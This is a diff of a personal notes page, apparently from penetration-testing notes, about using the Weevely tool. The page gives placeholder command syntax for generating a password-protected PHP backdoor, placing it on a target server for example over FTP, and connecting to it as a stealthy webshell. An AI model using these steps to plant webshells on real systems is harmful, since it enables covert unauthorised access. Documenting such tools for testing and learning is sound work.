@@ -5,7 +5,7 @@ In this page, I detail my usage of using Weevely for a stealthy webshell.
 To initiate a Weeveky session, first you have to generate a PHP backdoor with the command syntax:
 * ```weevely generate {PASSWORD} {FILE_PATH}```
 
-Then you get the backdoor onto the target system, such as with ftp, and initate a Weevely session with the following command syntax:
+Then you get the backdoor onto the target system, such as with ftp, and initate a Weevely session from the host system with the following command syntax:
 * ```weevely {HTTP/s_ADDRESS_OF_HOST_TO_BACKDOOR} {PASSWORD_OF_BACKDOOR}```
 
 #### Benefit of Weevely
